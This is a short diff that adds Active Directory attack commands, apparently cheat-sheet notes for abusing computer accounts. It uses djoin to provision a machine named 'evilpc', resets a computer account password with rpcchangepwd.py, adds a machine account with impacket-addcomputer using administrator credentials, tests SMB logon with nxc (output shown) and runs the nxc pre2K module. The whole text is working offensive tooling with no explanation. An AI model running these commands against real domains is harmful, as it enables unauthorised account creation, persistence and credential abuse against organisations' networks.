@@ -1,0 +1,8 @@
+djoin /PROVISION /DOMAIN <fqdn> /MACHINE evilpc /SAVEFILE C:\temp\evilpc.txt /DEFPWD /PRINTBLOB /NETBIOS evilpc
+python3 rpcchangepwd.py '<DOMAIN>/COMPUTER>$':'<PASSWORD>'@<DC IP> -newpass '<PASS>'
+$ impacket-addcomputer -dc-ip 10.10.10.10 EXODIA.LOCAL/Administrator:P@ssw0rd -computer-name swkserver -computer-pass swkserver
+[*] Successfully added machine account swkserver$ with password swkserver.
+$ nxc smb 10.10.10.10 -u 'swkserver$' -p swkserver
+SMB         10.10.10.10    445    WIN-8OJFTLMU1IG  [*] Windows 10 / Server 2019 Build 17763 x64 (name:WIN-8OJFTLMU1IG) (domain:EXODIA.LOCAL) (signing:True) (SMBv1:False)
+SMB         10.10.10.10    445    WIN-8OJFTLMU1IG  [-] EXODIA.LOCAL\swkserver$:swkserver STATUS_NOLOGON_WORKSTATION_TRUST_ACCOUNT
+nxc -u username -p password -M pre2K
